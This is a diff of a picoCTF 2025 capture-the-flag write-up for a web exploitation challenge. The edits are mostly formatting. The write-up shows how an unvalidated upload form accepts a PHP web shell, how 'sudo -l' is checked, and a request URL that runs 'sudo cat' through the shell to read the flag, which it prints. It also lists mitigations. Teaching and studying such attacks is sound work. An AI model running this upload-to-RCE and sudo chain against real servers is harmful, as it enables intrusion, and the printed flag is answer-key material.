@@ -1,11 +1,11 @@
 # n0s4n1ty 1
 
-| **Challenge** | n0s4n1ty 1 |
-|--------------|------------|
-| **Event** | picoCTF 2025 |
-| **Category** | Web Exploitation |
-| **Difficulty** | Easy |
-| **Author** | Prince Niyonshuti N. |
+| **Challenge**  | n0s4n1ty 1           |
+| -------------- | -------------------- |
+| **Event**      | picoCTF 2025         |
+| **Category**   | Web Exploitation     |
+| **Difficulty** | Easy                 |
+| **Author**     | Prince Niyonshuti N. |
 
 ---
 
@@ -13,7 +13,7 @@
 
 > A developer has added profile picture upload functionality to a website. However, the implementation is flawed, and it presents an opportunity for you. Your mission, should you choose to accept it, is to navigate to the provided web page and locate the file upload area. Your ultimate goal is to find the hidden flag located in the `/root` directory.
 
-## Hint
+## Hints
 
 > File upload was not sanitized.
 
@@ -29,10 +29,12 @@ The challenge immediately suggests investigating the file upload mechanism, espe
 
 The main questions are:
 
-- Are only image files accepted?
-- Is the file extension validated?
-- Is the uploaded file stored in a web-accessible directory?
-- Can the server execute uploaded server-side code?
+* Are only image files accepted?
+* Is the file extension properly validated?
+* Is the uploaded file stored in a web-accessible directory?
+* Can the server execute uploaded server-side code?
+
+![Initial Application](LFE.png)
 
 ---
 
@@ -40,7 +42,7 @@ The main questions are:
 
 The upload functionality does not properly validate the uploaded file.
 
-Instead of restricting uploads to legitimate image formats, a PHP file can be uploaded successfully.
+Instead of restricting uploads to legitimate image files, a PHP file can be uploaded successfully.
 
 A PHP web shell was uploaded:
 
@@ -55,6 +57,8 @@ The file shell.php has been uploaded
 Path: uploads/shell.php
 ```
 
+![Successful File Upload](fileSuccessUpload.png)
+
 This reveals that the uploaded file is stored inside a web-accessible directory:
 
 ```text
@@ -63,7 +67,7 @@ This reveals that the uploaded file is stored inside a web-accessible directory:
 
 Because the server processes PHP files, the uploaded file can be executed remotely.
 
-This turns the file upload vulnerability into **Remote Code Execution (RCE)**.
+This turns the file upload vulnerability into a **Remote Code Execution (RCE)** primitive.
 
 ---
 
@@ -94,21 +98,40 @@ Command output returned
 
 This provides command execution on the target system.
 
+The exploitation chain at this stage is:
+
+```text
+Upload shell.php
+      │
+      ▼
+Access shell.php through the browser
+      │
+      ▼
+Execute commands using the cmd parameter
+      │
+      ▼
+Obtain remote command execution
+```
+
 ---
 
 # Privilege Investigation
 
-The challenge hint suggests checking the current user's sudo permissions.
+The challenge provides the following hint:
 
-The following command was executed through the web shell:
+> Whenever you get a shell on a remote machine, check `sudo -l`.
 
-```text
+Therefore, the next step is to investigate the current user's sudo permissions:
+
+```bash
 sudo -l
 ```
 
-This allows us to determine whether the current user can execute commands with elevated privileges.
+This command displays the commands that the current user is allowed to execute with elevated privileges.
 
-The goal is to identify whether privileged commands can be executed without requiring a password.
+![Sudo Privileges](check_privilige.png)
+
+The output reveals the available privilege escalation path.
 
 ---
 
@@ -116,11 +139,13 @@ The goal is to identify whether privileged commands can be executed without requ
 
 The target file was then read using:
 
-```text
+```bash
 sudo cat /challenge/metadata.json
 ```
 
-The request was sent through the web shell:
+The command was executed through the uploaded PHP web shell.
+
+The request used to retrieve the file was:
 
 ```text
 http://standard-pizzas.picoctf.net:56001/uploads/shell.php?cmd=%20sudo%20cat%20/challenge/metadata.json
@@ -133,6 +158,8 @@ The server returned:
   "flag": "picoCTF{wh47_c4n_u_d0_wPHP_7189176f}"
 }
 ```
+
+![Flag](flag.png)
 
 ---
 
@@ -156,7 +183,7 @@ Upload malicious PHP file
 Access uploaded file
           │
           ▼
-Remote Command Execution
+Remote Code Execution
           │
           ▼
 Check sudo permissions
@@ -179,12 +206,12 @@ The vulnerability is caused by insufficient validation of uploaded files.
 
 A secure implementation should validate:
 
-- File extension
-- MIME type
-- File content
-- File signature (magic bytes)
-- Storage location
-- Server-side execution permissions
+* File extension
+* MIME type
+* File content
+* File signature (magic bytes)
+* Storage location
+* Server-side execution permissions
 
 Simply checking the filename extension is not sufficient.
 
@@ -194,7 +221,9 @@ For example, an attacker may upload:
 shell.php
 ```
 
-If the file is stored in a directory where the web server executes PHP code, the upload functionality effectively becomes a remote code execution primitive.
+If the file is stored in a directory where the web server executes PHP code, the upload functionality effectively becomes a Remote Code Execution primitive.
+
+The core security issue is that user-controlled content is uploaded to a location where it can be interpreted as executable server-side code.
 
 ---
 
@@ -202,11 +231,11 @@ If the file is stored in a directory where the web server executes PHP code, the
 
 An attacker exploiting this vulnerability could:
 
-- upload arbitrary server-side code;
-- execute commands on the server;
-- access sensitive files;
-- potentially escalate privileges;
-- compromise the entire application or underlying host.
+* Upload arbitrary server-side code.
+* Execute commands on the server.
+* Access sensitive files.
+* Potentially escalate privileges.
+* Compromise the entire application or underlying host.
 
 The severity depends on the privileges of the web server user and the permissions available through `sudo`.
 
@@ -216,16 +245,16 @@ The severity depends on the privileges of the web server user and the permission
 
 To securely implement file uploads:
 
-- Allow only required file types.
-- Validate the actual file content, not only its extension.
-- Verify MIME types server-side.
-- Check file signatures (magic bytes).
-- Rename uploaded files using randomly generated names.
-- Store uploaded files outside the web root whenever possible.
-- Disable script execution in upload directories.
-- Apply least-privilege permissions to the web server user.
-- Carefully review and restrict `sudo` permissions.
-- Never allow uploaded user-controlled files to be executed as server-side code.
+* Allow only the required file types.
+* Validate the actual file content, not only the extension.
+* Verify MIME types server-side.
+* Check file signatures (magic bytes).
+* Rename uploaded files using randomly generated names.
+* Store uploaded files outside the web root whenever possible.
+* Disable script execution in upload directories.
+* Apply least-privilege permissions to the web server user.
+* Carefully review and restrict `sudo` permissions.
+* Never allow uploaded user-controlled files to be executed as server-side code.
 
 A secure architecture should ensure that an uploaded file is treated strictly as data, never as executable code.
 
@@ -237,6 +266,8 @@ A secure architecture should ensure that an uploaded file is treated strictly as
 picoCTF{wh47_c4n_u_d0_wPHP_7189176f}
 ```
 
+![Flag](flag.png)
+
 ---
 
 # Lessons Learned
@@ -247,4 +278,24 @@ The exploitation chain is particularly important:
 
 > **Unrestricted File Upload → Remote Code Execution → Privilege Abuse → Sensitive File Disclosure**
 
-The main lesson is that file uploads must be treated as untrusted input. Uploaded files should never be allowed to execute as server-side code, especially when they are stored in a web-accessible directory.
+The main lesson is that file uploads must be treated as untrusted input.
+
+Uploaded files should never be allowed to execute as server-side code, especially when they are stored in a web-accessible directory.
+
+The combination of an unrestricted file upload and excessive privileges can transform a simple web application vulnerability into full server compromise.
+
+---
+
+# Repository Structure
+
+The images are located in the same directory as the `README.md` file:
+
+```text
+.
+├── README.md
+├── LFE.png
+├── homepage.png
+├── flag.png
+├── fileSuccessUpload.png
+└── check_privilige.png
+```
